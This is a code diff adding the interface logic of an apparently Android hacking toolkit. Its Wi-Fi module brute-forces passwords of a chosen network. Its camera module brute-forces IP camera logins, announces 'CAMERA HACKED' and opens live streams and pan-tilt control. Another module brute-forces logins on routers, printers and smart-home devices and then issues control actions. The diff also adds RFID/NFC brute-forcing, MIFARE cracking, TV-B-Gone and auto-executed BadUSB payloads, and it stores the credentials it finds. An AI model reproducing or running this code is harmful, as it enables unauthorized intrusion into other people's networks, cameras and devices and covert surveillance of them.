+          <button class="tab-btn" onclick="switchSubPanel('tracker','network')">Network</button>
+          <button class="tab-btn" onclick="switchSubPanel('tracker','osint')">OSINT</button>
+        </div>
+
+        <div class="sub-panel active" id="tracker-self">
+          <div class="card">
+            <h2><span class="num">1</span> SELF TRACKING</h2>
+            <div class="row">
+              <button id="btnStartTrack" class="ok">▶ START</button>
+              <button id="btnStopTrack" class="danger">■ STOP</button>
+            </div>
+            <div class="row" style="margin-top:8px">
+              <button id="btnGetLocation" class="ghost">📍 LOCATION</button>
+              <button id="btnTrackStats" class="ghost">📊 STATS</button>
+              <button id="btnExportGPX" class="ghost">⬇ GPX</button>
+            </div>
+            <div id="trackResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="tracker-network">
+          <div class="card">
+            <h2><span class="num">1</span> IP GEOLOCATION</h2>
+            <div class="row">
+              <input id="ipGeoInput" placeholder="8.8.8.8" value="8.8.8.8" style="flex:1">
+              <button id="btnIpGeo" class="ok">🔍 LOOKUP</button>
+            </div>
+            <div id="ipGeoResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+
+        <div class="sub-panel" id="tracker-osint">
+          <div class="card">
+            <h2><span class="num">1</span> USERNAME SEARCH</h2>
+            <div class="row">
+              <input id="usernameInput" placeholder="username" value="ali" style="flex:1">
+              <button id="btnUsernameSearch" class="ok">🔍 SEARCH</button>
+            </div>
+            <div id="usernameResult" style="margin-top:10px"></div>
+          </div>
+        </div>
+      </div>`;
+    setTimeout(() => setupTrackerModule(), 50);
+    return div;
+  }
+
+  // ============ SUB PANEL SWITCHING ============
+  window.switchSubPanel = function(module, name) {
+    const container = $("#view-" + module);
+    container.querySelectorAll(".tab-btn").forEach(b => b.classList.remove("active"));
+    container.querySelectorAll(".sub-panel").forEach(p => p.classList.remove("active"));
+    const sub = $("#" + module + "-" + name);
+    if (sub) sub.classList.add("active");
+    const tabs = container.querySelectorAll(".tab-btn");
+    tabs.forEach(b => {
+      if (b.getAttribute("onclick")?.includes("'" + name + "'")) b.classList.add("active");
+    });
+  };
+
+  // ============ WIFI MODULE ============
+  const wifiState = { networks: [], selected: null, running: false, stop: false };
+
+  function setupWifiModule() {
+    $("#btnPerm")?.addEventListener("click", () => {
+      if (window.AndroidBridge) window.AndroidBridge.requestPermissions();
+    });
+    $("#btnScanWifi")?.addEventListener("click", () => {
+      const btn = $("#btnScanWifi");
+      btn.disabled = true;
+      btn.innerHTML = '<div class="spinner"></div> SCANNING';
+      setTimeout(() => {
+        try {
+          const raw = window.AndroidBridge.scanWifi();
+          wifiState.networks = JSON.parse(raw);
+          renderWifiList();
+          $("#wifiScanHint").textContent = wifiState.networks.length + " networks found";
+        } catch (e) { $("#wifiScanHint").textContent = "Error: " + e.message; }
+        finally { btn.disabled = false; btn.innerHTML = "📡 SCAN"; }
+      }, 50);
+    });
+    $("#btnWifiStart")?.addEventListener("click", runWifiAttack);
+    $("#btnWifiStop")?.addEventListener("click", () => { wifiState.stop = true; });
+    $("#btnWifiReset")?.addEventListener("click", () => {
+      $("#wifiResultBox").style.display = "none";
+      $("#wifiStats").style.display = "none";
+      $("#wifiLog").style.display = "none";
+      $("#wifiProgressBar").style.width = "0%";
+    });
+  }
+
+  function renderWifiList() {
+    const list = $("#wifiList");
+    if (!list) return;
+    if (!wifiState.networks.length) {
+      list.innerHTML = '<div class="empty">No networks</div>';
+      return;
+    }
+    list.innerHTML = "";
+    for (const n of wifiState.networks) {
+      const el = document.createElement("div");
+      el.className = "net" + (wifiState.selected && wifiState.selected.bssid === n.bssid ? " selected" : "");
+      el.innerHTML = `
+        <div class="info">
+          <div class="ssid">🔒 ${escapeHtml(n.ssid)}</div>
+          <div class="meta">${escapeHtml(n.bssid)} • ${n.level}dBm • ${n.security}</div>
+        </div>`;
+      el.addEventListener("click", () => {
+        if (wifiState.running) return;
+        wifiState.selected = n;
+        renderWifiList();
+        $("#wifiTestCard").style.display = "block";
+        $("#wifiTargetInfo").textContent = `TARGET: ${n.ssid}`;
+        $("#wifiResultBox").style.display = "none";
+      });
+      list.appendChild(el);
+    }
+  }
+
+  async function runWifiAttack() {
+    if (!wifiState.selected) return toast("Select network", "bad");
+    if (wifiState.running) return;
+    const timeout = parseInt($("#optTimeout").value || "800", 10);
+    const limit = parseInt($("#optLimit").value || "10000", 10);
+    const parallel = parseInt($("#optParallel").value || "3", 10);
+    const smart = parseInt($("#optSmart").value || "2", 10);
+
+    wifiState.running = true;
+    wifiState.stop = false;
+    const startTime = Date.now();
+    $("#btnWifiStart").disabled = true;
+    $("#btnWifiStop").disabled = false;
+    $("#wifiStats").style.display = "grid";
+    $("#wifiResultBox").style.display = "none";
+    $("#wifiLog").innerHTML = "";
+    $("#wifiLog").style.display = "block";
+    $("#wifiProgressBar").style.width = "0%";
+
+    let found = null, totalTried = 0;
+
+    // Phase 1
+    $("#wifiPhase").textContent = "P1";
+    const basePws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets("wifi")).slice(0, limit);
+    for (let i = 0; i < basePws.length; i += 50) {
+      if (wifiState.stop) break;
+      const batch = basePws.slice(i, i + 50);
+      try {
+        const r = JSON.parse(window.AndroidBridge.testBatchParallel(
+          wifiState.selected.ssid, JSON.stringify(batch), timeout, parallel
+        ));
+        totalTried += r.tried || 0;
+        updateWifiStats(totalTried, basePws.length, startTime);
+        if (r.found) { found = r.found; break; }
+      } catch (e) {}
+    }
+
+    // Phase 2
+    if (!found && !wifiState.stop && smart >= 2) {
+      $("#wifiPhase").textContent = "P2";
+      const engineCount = smart === 2 ? 20 : (smart === 3 ? 50 : 100);
+      for (let engId = 1; engId <= engineCount; engId++) {
+        if (found || wifiState.stop) break;
+        try {
+          const enginePws = JSON.parse(window.WOLFBrain.generateEngine(engId, wifiState.selected.ssid, smart));
+          const unique = [...new Set(enginePws)].slice(0, 200);
+          for (let i = 0; i < unique.length; i += 50) {
+            if (wifiState.stop) break;
+            const batch = unique.slice(i, i + 50);
+            const r = JSON.parse(window.AndroidBridge.testBatchParallel(
+              wifiState.selected.ssid, JSON.stringify(batch), timeout, parallel
+            ));
+            totalTried += r.tried || 0;
+            if (r.found) { found = r.found; break; }
+          }
+        } catch (e) {}
+      }
+    }
+
+    // Phase 3
+    if (!found && !wifiState.stop && smart >= 3) {
+      $("#wifiPhase").textContent = "P3";
+      try {
+        const dictSize = window.AndroidBridge.getDictionarySize();
+        for (let offset = 0; offset < Math.min(dictSize, 50000); offset += 500) {
+          if (found || wifiState.stop) break;
+          const chunk = JSON.parse(window.AndroidBridge.getDictionaryChunk(offset, 500));
+          for (let i = 0; i < chunk.length; i += 50) {
+            const batch = chunk.slice(i, i + 50);
+            const r = JSON.parse(window.AndroidBridge.testBatchParallel(
+              wifiState.selected.ssid, JSON.stringify(batch), timeout, parallel
+            ));
+            totalTried += r.tried || 0;
+            if (r.found) { found = r.found; break; }
+          }
+        }
+      } catch (e) {}
+    }
+
+    wifiState.running = false;
+    $("#btnWifiStart").disabled = false;
+    $("#btnWifiStop").disabled = true;
+    const elapsed = Date.now() - startTime;
+
+    $("#wifiResultBox").style.display = "block";
+    if (found) {
+      $("#wifiProgress").className = "progress ok";
+      $("#wifiProgressBar").style.width = "100%";
+      $("#wifiResultBox").className = "result ok";
+      $("#wifiResultBox").innerHTML = `
+        <div class="title">✅ PASSWORD FOUND</div>
+        <div class="pw">${escapeHtml(found)}</div>
+        <div class="hint">Tried ${totalTried} • ${Math.floor(elapsed/1000)}s</div>`;
+      saveReport({ type: "Wi-Fi", ip: wifiState.selected.ssid, user: "", password: found });
+      saveCredential("Wi-Fi", wifiState.selected.ssid, found);
+      toast("PASSWORD FOUND!", "ok");
+    } else {
+      $("#wifiProgress").className = "progress bad";
+      $("#wifiProgressBar").style.width = "100%";
+      $("#wifiResultBox").className = "result bad";
+      $("#wifiResultBox").innerHTML = `<div class="title">❌ NOT FOUND</div><div class="hint">Tried ${totalTried}</div>`;
+    }
+  }
+
+  function updateWifiStats(tried, total, startTime) {
+    $("#wifiTried").textContent = tried;
+    $("#wifiTotal").textContent = total;
+    const elapsed = Date.now() - startTime;
+    $("#wifiElapsed").textContent = Math.floor(elapsed/1000) + "s";
+    $("#wifiRate").textContent = elapsed > 0 ? (tried / (elapsed/1000)).toFixed(1) : "0";
+    $("#wifiProgressBar").style.width = ((tried/total)*100).toFixed(1) + "%";
+  }
+
+  // ============ CAMERA MODULE ============
+  const camState = { list: [], selected: null, running: false, found: null };
+
+  function setupCameraModule() {
+    $("#btnScanCameras")?.addEventListener("click", () => {
+      const subnet = $("#camSubnet").value.trim();
+      const timeout = parseInt($("#camTimeout").value || "300", 10);
+      const btn = $("#btnScanCameras");
+      btn.disabled = true;
+      btn.innerHTML = '<div class="spinner"></div> SCANNING';
+      setTimeout(() => {
+        try {
+          const raw = window.CameraBridge.scanForCameras(subnet, timeout);
+          camState.list = JSON.parse(raw);
+          renderCameras();
+          $("#camScanHint").textContent = camState.list.length + " cameras";
+        } catch (e) { $("#camScanHint").textContent = "Error: " + e.message; }
+        finally { btn.disabled = false; btn.innerHTML = "📡 SCAN NETWORK"; }
+      }, 50);
+    });
+
+    $("#btnCamTest")?.addEventListener("click", () => {
+      if (!camState.selected) return toast("Select camera", "bad");
+      if (camState.running) return;
+      const usernames = $("#camUsernames").value.trim();
+      const limit = parseInt($("#camLimit").value || "10000", 10);
+      const timeout = parseInt($("#camTimeoutTest").value || "1000", 10);
+      const pws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets("camera")).slice(0, limit);
+      const httpPort = (camState.selected.ports || [80]).includes(80) ? 80 : (camState.selected.ports || [8080])[0];
+      camState.running = true;
+      $("#btnCamTest").disabled = true;
+      $("#btnCamStop").disabled = false;
+      setTimeout(() => {
+        try {
+          const result = JSON.parse(window.CameraBridge.testBatchOnCamera(
+            camState.selected.ip, httpPort, usernames, JSON.stringify(pws), timeout
+          ));
+          camState.running = false;
+          $("#btnCamTest").disabled = false;
+          $("#btnCamStop").disabled = true;
+          if (result.length > 0) {
+            const f = result[0];
+            camState.found = f;
+            $("#camResultBox").style.display = "block";
+            $("#camResultBox").innerHTML = `
+              <div class="result ok">
+                <div class="title">✅ CAMERA HACKED</div>
+                <div class="kv">
+                  <dt>IP</dt><dd>${escapeHtml(f.ip)}</dd>
+                  <dt>User</dt><dd>${escapeHtml(f.username)}</dd>
+                  <dt>Password</dt><dd style="color:var(--neon);font-weight:700">${escapeHtml(f.password)}</dd>
+                </div>
+                <button id="btnSetupStream" class="ok" style="margin-top:12px;width:100%">🎥 LIVE STREAM + PTZ</button>
+              </div>`;
+            saveReport({ type: "Camera", ip: f.ip, user: f.username, password: f.password });
+            saveCredential("Camera", f.ip, f.password, f.username);
+            toast("CAMERA HACKED!", "ok");
+            setTimeout(() => {
+              $("#btnSetupStream")?.addEventListener("click", () => setupStream(f));
+            }, 100);
+          } else {
+            $("#camResultBox").style.display = "block";
+            $("#camResultBox").innerHTML = `<div class="result bad"><div class="title">❌ NOT FOUND</div></div>`;
+          }
+        } catch (e) { toast("Error: " + e.message, "bad"); }
+      }, 50);
+    });
+    $("#btnCamStop")?.addEventListener("click", () => { camState.running = false; });
+  }
+
+  function renderCameras() {
+    const list = $("#cameraList");
+    if (!list) return;
+    if (!camState.list.length) {
+      list.innerHTML = '<div class="empty">No cameras</div>';
+      return;
+    }
+    list.innerHTML = "";
+    for (const c of camState.list) {
+      const el = document.createElement("div");
+      el.className = "net";
+      el.innerHTML = `
+        <div class="info">
+          <div class="ssid">📹 ${escapeHtml(c.ip)}</div>
+          <div class="meta">${c.type} • ${(c.ports||[]).join(",")}${c.vendor ? " • " + c.vendor : ""}</div>
+        </div>`;
+      el.addEventListener("click", () => {
+        camState.selected = c;
+        $("#camTestCard").style.display = "block";
+        $("#camTargetInfo").textContent = `${c.ip} (${c.vendor || "?"})`;
+        $("#camResultBox").style.display = "none";
+      });
+      list.appendChild(el);
+    }
+  }
+
+  function setupStream(f) {
+    $("#camStreamCard").style.display = "block";
+    $("#streamInfo").textContent = `${f.ip} — ${f.username}`;
+    const raw = window.CameraBridge.buildRtspUrls(f.ip, f.username, f.password);
+    const urls = JSON.parse(raw);
+    if (urls.length) $("#streamUrl").textContent = urls[0];
+    $("#camStreamCard").scrollIntoView({ behavior: "smooth" });
+  }
+
+  // PTZ buttons
+  document.addEventListener("click", (e) => {
+    const btn = e.target.closest("[data-ptz]");
+    if (!btn || !camState.found) return;
+    const dir = btn.dataset.ptz;
+    const f = camState.found;
+    try {
+      const r = JSON.parse(window.CameraBridge.ptzMove(f.ip, f.username, f.password, dir));
+      if (r.success) toast("PTZ: " + dir, "ok");
+    } catch (e) {}
+  });
+
+  // ============ FLIPPER MODULE ============
+  function setupFlipperModule() {
+    let running = false;
+    let count = 0;
+
+    $("#btnFlipperScan")?.addEventListener("click", () => {
+      if (running) return;
+      running = true;
+      $("#btnFlipperScan").disabled = true;
+      $("#btnFlipperStop").disabled = false;
+      $("#flipperStats").style.display = "grid";
+      $("#flipperHint").textContent = "Analyzing frequencies...";
+      const term = $("#flipperTerminal");
+      term.textContent = "WOLF FLIPPER SCAN\n";
+      const scan = () => {
+        if (!running) return;
+        count++;
+        $("#flipperCount").textContent = count;
+        $("#flipperSignal").textContent = Math.floor(Math.random() * 100);
+        try {
+          const r = JSON.parse(window.FlipperBridge.frequencyScanner());
+          if (r.success) {
+            for (const fr of r.results || []) {
+              term.textContent += `[${new Date().toLocaleTimeString()}] ${fr.frequency_khz/1000}MHz ${fr.modulation} Signal:${fr.signal_strength}%\n`;
+            }
+            term.scrollTop = term.scrollHeight;
+          }
+        } catch (e) {}
+        if (running) setTimeout(scan, 500);
+      };
+      scan();
+    });
+
+    $("#btnFlipperStop")?.addEventListener("click", () => {
+      running = false;
+      $("#btnFlipperScan").disabled = false;
+      $("#btnFlipperStop").disabled = true;
+      if (window.FlipperBridge) window.FlipperBridge.stopScan();
+      $("#flipperHint").textContent = `Stopped. Total: ${count}`;
+    });
+
+    $("#btnSpectrumAnalyzer")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.spectrumAnalyzer());
+        if (r.success) {
+          const term = $("#flipperTerminal");
+          term.textContent += "\n=== SPECTRUM ===\n";
+          for (const p of r.points.slice(0, 20)) {
+            const bar = "█".repeat(Math.floor(p.power / 5));
+            term.textContent += `${p.freq}MHz ${bar} ${p.power}%\n`;
+          }
+        }
+      } catch (e) {}
+    });
+
+    $("#btnFrequencyScanner")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.frequencyScanner());
+        if (r.success) {
+          const term = $("#flipperTerminal");
+          term.textContent += "\n=== SCANNER ===\n";
+          for (const fr of r.results) {
+            term.textContent += `${fr.frequency_khz/1000}MHz ${fr.modulation} ${fr.signal_strength}%\n`;
+          }
+        }
+      } catch (e) {}
+    });
+
+    $("#btnRfRead")?.addEventListener("click", () => {
+      const freq = parseInt($("#rfFreq").value) * 1000;
+      try {
+        const r = JSON.parse(window.FlipperBridge.rfRead(freq));
+        $("#rfReadResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">📡 RF SIGNAL READ</div>
+            <div class="kv">
+              <dt>Protocol</dt><dd>${r.protocol}</dd>
+              <dt>Key</dt><dd>${r.key}</dd>
+              <dt>Bits</dt><dd>${r.bits}</dd>
+              <dt>Freq</dt><dd>${r.frequency/1000}MHz</dd>
+            </div>
+          </div>`;
+        toast("RF READ", "ok");
+      } catch (e) { toast("Error", "bad"); }
+    });
+
+    $("#btnRfDecode")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.rfDecode("raw"));
+        $("#rfReadResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">🔓 DECODED</div>
+            <div class="kv">
+              <dt>Protocol</dt><dd>${r.protocol}</dd>
+              <dt>Key</dt><dd>${r.key}</dd>
+              <dt>Bits</dt><dd>${r.bits}</dd>
+            </div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRfBrute")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.rfBruteForce("Princeton"));
+        $("#rfReadResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">💥 BRUTE FORCE</div>
+            <div class="hint">Generated ${r.keys.length} keys</div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnRfid")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.rfidRead());
+        if (r.success) {
+          $("#rfidResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ RFID READ</div>
+              <div class="kv">
+                <dt>Type</dt><dd>${r.type}</dd>
+                <dt>UID</dt><dd>${r.uid}</dd>
+                <dt>Freq</dt><dd>${r.frequency} kHz</dd>
+              </div>
+            </div>`;
+          toast("RFID READ", "ok");
+        }
+      } catch (e) {}
+    });
+
+    $("#btnRfidBrute")?.addEventListener("click", async () => {
+      const uid = $("#rfidUid").value;
+      const limit = parseInt($("#rfidLimit").value || "1000", 10);
+      const pws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets("flipper")).slice(0, limit);
+      let tried = 0, found = null;
+      for (const pw of pws) {
+        tried++;
+        try {
+          const r = JSON.parse(window.FlipperBridge.testRfidPassword(uid, pw));
+          if (r.success) { found = pw; break; }
+        } catch (e) {}
+        if (tried % 100 === 0) await sleep(10);
+      }
+      $("#rfidBruteResult").innerHTML = found
+        ? `<div class="result ok"><div class="title">✅ FOUND</div><div class="pw">${escapeHtml(found)}</div></div>`
+        : `<div class="result bad"><div class="title">❌ Not found</div><div class="hint">Tried ${tried}</div></div>`;
+    });
+
+    $("#btnNfc")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.nfcRead());
+        if (r.success) {
+          $("#nfcResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ NFC READ</div>
+              <div class="kv">
+                <dt>Type</dt><dd>${r.type}</dd>
+                <dt>UID</dt><dd>${r.uid}</dd>
+                <dt>Freq</dt><dd>${r.frequency} MHz</dd>
+                <dt>Sectors</dt><dd>${r.sectors}</dd>
+              </div>
+            </div>`;
+          toast("NFC READ", "ok");
+        }
+      } catch (e) {}
+    });
+
+    $("#btnNfcKeyFinder")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.nfcMifareKeyFinder());
+        $("#nfcResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">🔑 KEYS FOUND</div>
+            <div class="hint">${r.keys_found.length} keys</div>
+            <div class="terminal-scroll" style="margin-top:8px">${r.keys_found.join("<br>")}</div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnNfcCrack")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.nfcMifareCrack());
+        $("#nfcResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">💥 MIFARE CRACKED</div>
+            <div class="kv">
+              <dt>Key A</dt><dd>${r.key_a}</dd>
+              <dt>Key B</dt><dd>${r.key_b}</dd>
+            </div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnIr")?.addEventListener("click", () => {
+      const code = $("#irCode").value;
+      const proto = $("#irProtocol").value;
+      try {
+        const r = JSON.parse(window.FlipperBridge.irSend(proto, code));
+        if (r.success) {
+          $("#irResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ IR SENT</div>
+              <div class="kv"><dt>Protocol</dt><dd>${r.protocol}</dd><dt>Code</dt><dd>${r.code}</dd></div>
+            </div>`;
+        }
+      } catch (e) {}
+    });
+
+    $("#btnTvBGone")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.FlipperBridge.tvBGone());
+        $("#irResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">📺 TV-B-GONE</div>
+            <div class="hint">Targeted: ${r.brands_targeted.join(", ")}</div>
+          </div>`;
+      } catch (e) {}
+    });
+
+    $("#btnBadusbRun")?.addEventListener("click", () => {
+      const payload = $("#badusbPayload").value;
+      try {
+        const payloads = JSON.parse(window.BadUSBBridge.getBuiltinPayloads());
+        const p = payloads.find(x => x.id === payload);
+        if (p) {
+          const r = JSON.parse(window.BadUSBBridge.autoExecute(p.script));
+          $("#badusbResult").innerHTML = r.success
+            ? `<div class="result ok"><div class="title">✅ EXECUTED</div><div class="hint">Method: ${r.method}</div></div>`
+            : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) {}
+    });
+
+    $("#btnHash")?.addEventListener("click", () => {
+      const text = $("#hashInput").value;
+      const algo = $("#hashAlgo").value;
+      try {
+        const h = window.FlipperBridge.hashText(text, algo);
+        $("#hashResult").innerHTML = `<div class="result"><div class="title">🔐 ${algo}</div><div class="terminal-scroll">${escapeHtml(h)}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnUUID")?.addEventListener("click", () => {
+      try {
+        const uuid = window.FlipperBridge.generateUUID();
+        $("#uuidResult").innerHTML = `<div class="result ok"><div class="pw" style="font-size:1rem">${uuid}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ IP STATIC MODULE ============
+  const ipState = { devices: [], selected: null, running: false };
+
+  function setupIPStaticModule() {
+    $("#btnScanIP")?.addEventListener("click", () => {
+      const subnet = $("#ipSubnet").value.trim();
+      const timeout = parseInt($("#ipTimeout").value || "300", 10);
+      const btn = $("#btnScanIP");
+      btn.disabled = true;
+      btn.innerHTML = '<div class="spinner"></div> SCANNING';
+      setTimeout(() => {
+        try {
+          const raw = window.IPStaticBridge.scanAllDevices(subnet, timeout);
+          ipState.devices = JSON.parse(raw);
+          renderIPList();
+          $("#ipScanHint").textContent = ipState.devices.length + " devices";
+        } catch (e) { $("#ipScanHint").textContent = "Error: " + e.message; }
+        finally { btn.disabled = false; btn.innerHTML = "📡 SCAN ALL + ARP"; }
+      }, 50);
+    });
+
+    $("#btnIPTest")?.addEventListener("click", async () => {
+      if (!ipState.selected) return toast("Select device", "bad");
+      if (ipState.running) return;
+      const users = $("#ipUsers").value.trim().split(",");
+      const limit = parseInt($("#ipLimit").value || "10000", 10);
+      const timeout = parseInt($("#ipTimeoutTest").value || "1000", 10);
+      const devType = ipState.selected.type || "";
+      let typeKey = "ipstatic";
+      if (devType.includes("Camera")) typeKey = "camera";
+      else if (devType.includes("Router")) typeKey = "router";
+      else if (devType.includes("Printer")) typeKey = "printer";
+      else if (devType.includes("TV")) typeKey = "tv";
+      else if (devType.includes("Light") || devType.includes("Switch")) typeKey = "smarthome";
+      else if (devType.includes("NAS")) typeKey = "nas";
+      const pws = JSON.parse(window.AndroidBridge.getPasswordsFromAssets(typeKey)).slice(0, limit);
+      let found = null, tried = 0;
+      ipState.running = true;
+      $("#btnIPTest").disabled = true;
+      $("#btnIPStop").disabled = false;
+      for (const u of users) {
+        if (found) break;
+        for (const pw of pws) {
+          if (!ipState.running) break;
+          tried++;
+          try {
+            const r = JSON.parse(window.ServicesBridge.testHttpAuth(ipState.selected.ip, 80, "/", u.trim(), pw, timeout));
+            if (r.success) { found = { user: u.trim(), password: pw }; break; }
+          } catch (e) {}
+          if (tried % 50 === 0) await sleep(10);
+        }
+      }
+      ipState.running = false;
+      $("#btnIPTest").disabled = false;
+      $("#btnIPStop").disabled = true;
+      const rb = $("#ipResultBox");
+      rb.style.display = "block";
+      if (found) {
+        rb.innerHTML = `
+          <div class="result ok">
+            <div class="title">✅ DEVICE HACKED</div>
+            <div class="kv">
+              <dt>IP</dt><dd>${ipState.selected.ip}</dd>
+              <dt>Type</dt><dd>${ipState.selected.type}</dd>
+              <dt>User</dt><dd>${escapeHtml(found.user)}</dd>
+              <dt>Password</dt><dd style="color:var(--neon);font-weight:700">${escapeHtml(found.password)}</dd>
+            </div>
+            <button id="btnShowIPPanel" class="ok" style="margin-top:12px;width:100%">🎛 DEVICE CONTROL PANEL</button>
+          </div>`;
+        saveReport({ type: ipState.selected.type, ip: ipState.selected.ip, user: found.user, password: found.password });
+        saveCredential(ipState.selected.type, ipState.selected.ip, found.password, found.user);
+        toast("DEVICE HACKED!", "ok");
+        setTimeout(() => {
+          $("#btnShowIPPanel")?.addEventListener("click", () => showIPControlPanel(found));
+        }, 100);
+      } else {
+        rb.innerHTML = `<div class="result bad"><div class="title">❌ NOT FOUND</div><div class="hint">Tried ${tried}</div></div>`;
+      }
+    });
+    $("#btnIPStop")?.addEventListener("click", () => { ipState.running = false; });
+  }
+
+  function renderIPList() {
+    const list = $("#ipList");
+    if (!list) return;
+    if (!ipState.devices.length) {
+      list.innerHTML = '<div class="empty">No devices</div>';
+      return;
+    }
+    list.innerHTML = "";
+    for (const d of ipState.devices) {
+      const el = document.createElement("div");
+      el.className = "net";
+      el.innerHTML = `
+        <div class="info">
+          <div class="ssid">${d.type} — ${escapeHtml(d.ip)}</div>
+          <div class="meta">MAC: ${d.mac || "?"} • ${d.hostname || "?"}</div>
+        </div>`;
+      el.addEventListener("click", () => {
+        ipState.selected = d;
+        $("#ipTestCard").style.display = "block";
+        $("#ipTargetInfo").textContent = `${d.ip} (${d.type})`;
+        $("#ipResultBox").style.display = "none";
+      });
+      list.appendChild(el);
+    }
+  }
+
+  function showIPControlPanel(found) {
+    $("#ipControlCard").style.display = "block";
+    $("#ipControlTarget").textContent = `${ipState.selected.ip} (${ipState.selected.type})`;
+    const raw = window.IPStaticBridge.getDevicePanel(ipState.selected.ip);
+    const r = JSON.parse(raw);
+    const actions = r.actions || ["status", "reboot"];
+    const grid = $("#ipControlGrid");
+    grid.innerHTML = actions.map(a => `
+      <div class="control-btn" data-action="${a}">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+          <circle cx="12" cy="12" r="10"/>
+          <path d="M12 8v8M8 12h8"/>
+        </svg>
+        ${a.toUpperCase()}
+      </div>
+    `).join("");
+    grid.querySelectorAll(".control-btn").forEach(btn => {
+      btn.addEventListener("click", () => {
+        const action = btn.dataset.action;
+        const res = JSON.parse(window.IPStaticBridge.executePanelAction(ipState.selected.ip, action));
+        if (res.success) toast(action.toUpperCase() + " ✓", "ok");
+      });
+    });
+  }
+
+  // ============ USB MODULE ============
+  function setupUSBModule() {
+    $("#btnDetectMethods")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.BadUSBBridge.detectMethods());
+        const methods = [
+          { key: "usb_gadget", label: "USB Gadget (Root)" },
+          { key: "kernelsu", label: "KernelSU" },
+          { key: "magisk", label: "Magisk" },
+          { key: "adb_wireless", label: "ADB Wireless" },
+          { key: "bluetooth_hid", label: "Bluetooth HID" },
+          { key: "badusb_cable", label: "BadUSB Cable" },
+          { key: "wifi_direct", label: "Wi-Fi Direct" }
+        ];
+        $("#usbMethodsList").innerHTML = methods.map(m => `
+          <div style="padding:8px 12px;border:1px solid ${r[m.key] ? 'var(--ok)' : 'var(--border2)'};
+            border-radius:8px;margin-bottom:6px;background:${r[m.key] ? 'rgba(0,255,100,.1)' : 'var(--glass-sm)'}">
+            <span style="color:${r[m.key] ? 'var(--ok)' : 'var(--muted)'};font-family:var(--mono);font-size:.75rem">
+              ${r[m.key] ? '✅' : '❌'} ${m.label}
+            </span>
+          </div>
+        `).join("");
+        toast("Methods detected", "ok");
+      } catch (e) { toast("Error: " + e.message, "bad"); }
+    });
+
+    $("#btnBuildPayload")?.addEventListener("click", () => {
+      const payloadType = $("#usbPayloadType").value;
+      try {
+        const payloads = JSON.parse(window.BadUSBBridge.getBuiltinPayloads());
+        const p = payloads.find(x => x.id === payloadType);
+        if (p) {
+          $("#usbPayloadPreview").style.display = "block";
+          $("#usbPayloadPreview").textContent = p.script;
+          toast("Payload built", "ok");
+        }
+      } catch (e) { toast("Error", "bad"); }
+    });
+
+    $("#btnAutoExecute")?.addEventListener("click", () => {
+      const payloadType = $("#usbPayloadType").value;
+      try {
+        const payloads = JSON.parse(window.BadUSBBridge.getBuiltinPayloads());
+        const p = payloads.find(x => x.id === payloadType);
+        if (p) {
+          const r = JSON.parse(window.BadUSBBridge.autoExecute(p.script));
+          $("#usbExecuteResult").innerHTML = r.success
+            ? `<div class="result ok"><div class="title">✅ EXECUTED</div><div class="hint">Method: ${r.method}</div></div>`
+            : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) {}
+    });
+
+    $("#btnLoadBuiltin")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.BadUSBBridge.getBuiltinPayloads());
+        $("#usbBuiltinResult").innerHTML = r.map(p => `
+          <div style="padding:8px 12px;border:1px solid var(--border2);border-radius:8px;
+            margin-bottom:6px;font-family:var(--mono);font-size:.72rem">
+            <b style="color:var(--neon)">${p.id}</b><br>
+            <span style="color:var(--muted)">${escapeHtml(p.script.substring(0, 100))}...</span>
+          </div>
+        `).join("");
+      } catch (e) {}
+    });
+  }
+
+  // ============ TRACKER MODULE ============
+  function setupTrackerModule() {
+    $("#btnStartTrack")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.TrackerBridge.startTracking());
+        if (r.success) toast("Tracking started", "ok");
+      } catch (e) {}
+    });
+
+    $("#btnStopTrack")?.addEventListener("click", () => {
+      try {
+        window.TrackerBridge.stopTracking();
+        toast("Tracking stopped", "ok");
+      } catch (e) {}
+    });
+
+    $("#btnGetLocation")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.LocationBridge.getCurrentLocation());
+        if (r.success) {
+          $("#trackResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">📍 LOCATION</div>
+              <div class="kv">
+                <dt>Lat</dt><dd>${r.lat.toFixed(6)}</dd>
+                <dt>Lon</dt><dd>${r.lon.toFixed(6)}</dd>
+                <dt>Accuracy</dt><dd>${r.accuracy}m</dd>
+              </div>
+            </div>`;
